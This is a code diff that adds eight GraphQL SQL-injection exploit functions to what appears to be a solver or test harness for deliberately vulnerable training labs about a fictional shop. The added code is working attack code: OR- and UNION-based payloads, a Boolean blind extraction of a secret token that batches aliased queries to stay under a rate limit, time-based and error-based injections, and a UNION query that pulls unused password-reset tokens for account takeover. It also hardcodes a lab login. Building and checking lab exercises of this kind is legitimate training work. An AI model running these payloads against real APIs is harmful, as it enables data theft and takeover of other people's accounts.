@@ -409,6 +409,88 @@ def x_soap08(env, c, inst, mode):
             return
 
 
+# ---------------------------------------------------------------------- API labs: GraphQL (NexaMart Next)
+def gql(c, query: str, variables: dict | None = None):
+    """A GraphQL POST as the walkthroughs send it; returns the JSON answer (or {} when there is none)."""
+    body = {"query": query, **({"variables": variables} if variables is not None else {})}
+    return c.post("/graphql", json=body).get_json(silent=True) or {}
+
+
+def x_gql01(env, c, inst, mode):
+    fields = gql(c, "{ __schema { mutationType { fields { name } } } }")["data"]["__schema"]["mutationType"]["fields"]
+    assert "applyPromotion" in [f["name"] for f in fields]  # introspection lists it; the client never calls it
+    login(c, "casey.morgan", "NexaShop!24")
+    t = csrf(c, "/products/3")
+    c.post("/cart/add", data={"product_id": "3", "qty": "1", "csrf_token": t})
+    gql(c, 'mutation { applyPromotion(code: "x\' OR is_internal = 1 AND is_active = 1-- -") { code description } }')
+    c.post("/checkout", data={"csrf_token": t, "recipient": "Casey Morgan", "line1": "1 Test St", "city": "Austin",
+                              "region": "TX", "postal_code": "78701", "shipping": "standard", "payment": "nexapay"})
+
+
+def x_gql02(env, c, inst, mode):
+    c.get("/graphql", query_string={
+        "query": "query Deals($tag: String!) { deals(tag: $tag) { sku name price } }",
+        "variables": '{"tag":"x\' UNION SELECT NULL,NULL,NULL--"}'})
+
+
+def x_gql03(env, c, inst, mode):
+    def ask(questions: list[str]) -> list[bool] | None:
+        fields = " ".join(f'p{i}: usernameAvailable(username: "administrator\' AND {q}-- -")'
+                          for i, q in enumerate(questions))
+        data = gql(c, "{ " + fields + " }").get("data")
+        return [not data[f"p{i}"] for i in range(len(questions))] if data else None  # taken = condition true
+
+    if ask(["1=1", "1=2"]) != [True, False]:
+        return  # no Boolean oracle (the secure lookup binds the username)
+    lo, hi = [47] * 20, [122] * 20
+    while any(a < b for a, b in zip(lo, hi)):  # 7 requests, 20 aliases each: under the 10-a-minute limit
+        mids = [(a + b) // 2 for a, b in zip(lo, hi)]
+        answers = ask([f"ASCII(SUBSTRING({TOKEN_SQL},{i + 1},1))>{m}" for i, m in enumerate(mids)])
+        assert answers is not None, "rate-limited during the aliased extraction"
+        for i, yes in enumerate(answers):
+            lo[i], hi[i] = (mids[i] + 1, hi[i]) if yes else (lo[i], mids[i])
+    takeover(env, "GQL-03", "".join(map(chr, lo)), mode)
+
+
+def x_gql04(env, c, inst, mode):
+    gql(c, 'query($b: String) { category(slug: "audio") { products(brand: $b) { id sku name brand } } }',
+        {"b": "x' OR 1=1--"})
+
+
+def x_gql05(env, c, inst, mode):
+    login(c, "casey.morgan", "NexaShop!24")
+    r = gql(c, "mutation($i: ProfileInput!) { updateProfile(input: $i) { firstName lastName } }",
+            {"i": {"lastName": "x' OR 1=1-- -"}})
+    assert r["data"]["updateProfile"]["lastName"] == "x' OR 1=1-- -"  # stored safely
+    gql(c, "{ me { deliveries { orderNumber shipName city } } }")
+
+
+def x_gql06(env, c, inst, mode):
+    login(c, "casey.morgan", "NexaShop!24")
+    r = gql(c, '{ me { orders(placedAfter: "yesterday") { orderNumber } } }')
+    assert "DateTime cannot represent" in r["errors"][0]["message"]
+    gql(c, "{ me { orders(placedAfter: \"2024-01-01'; WAITFOR DELAY '0:0:6'--\") { orderNumber } } }")
+
+
+def x_gql07(env, c, inst, mode):
+    r = gql(c, "{ __schema { queryType { fields { name } } } }")
+    assert "introspection has been disabled" in r["errors"][0]["message"]
+    assert "Did you mean 'stockAudit'?" in gql(c, "{ stock_audit }")["errors"][0]["message"]
+    messages = " ".join(e["message"] for e in gql(c, "{ stockAudit { skus } }")["errors"])
+    assert "Did you mean 'sku'?" in messages and "argument 'warehouse' of type 'String!'" in messages
+    gql(c, '{ stockAudit(warehouse: "x\' OR 1=CAST(current_user::text AS int)--") { sku } }')
+
+
+def x_gql08(env, c, inst, mode):
+    query = "query($f: JSON!) { productSearch(filter: $f) { id sku name price } }"
+    like = ("x' UNION SELECT NULL,u.username,r.token,NULL FROM password_resets r JOIN users u ON u.id=r.user_id "
+            "WHERE r.used_at IS NULL--")
+    assert "errors" not in gql(c, query, {"f": {"brand": "Aurevo'", "maxPrice": 300}})  # a brand string is escaped
+    rows = (gql(c, query, {"f": {"brand": {"like": like}}}).get("data") or {}).get("productSearch") or []
+    token = next((r["name"] for r in rows if r.get("sku") == "administrator"), None)
+    takeover(env, "GQL-08", token, mode)
+
+
 EXPLOITS = {
     "WHR-01": x_whr01, "WHR-02": x_whr02, "WHR-03": x_whr03, "WHR-04": x_whr04, "WHR-05": x_whr05,
     "UNI-01": x_uni01, "UNI-02": x_uni02, "UNI-03": x_uni03, "UNI-04": x_uni04, "UNI-05": x_uni05,
@@ -419,6 +501,8 @@ EXPLOITS = {
     "REST-06": x_rest06, "REST-07": x_rest07, "REST-08": x_rest08, "REST-09": x_rest09,
     "SOAP-01": x_soap01, "SOAP-02": x_soap02, "SOAP-03": x_soap03, "SOAP-04": x_soap04, "SOAP-05": x_soap05,
     "SOAP-06": x_soap06, "SOAP-07": x_soap07, "SOAP-08": x_soap08,
+    "GQL-01": x_gql01, "GQL-02": x_gql02, "GQL-03": x_gql03, "GQL-04": x_gql04, "GQL-05": x_gql05,
+    "GQL-06": x_gql06, "GQL-07": x_gql07, "GQL-08": x_gql08,
 }
 
 
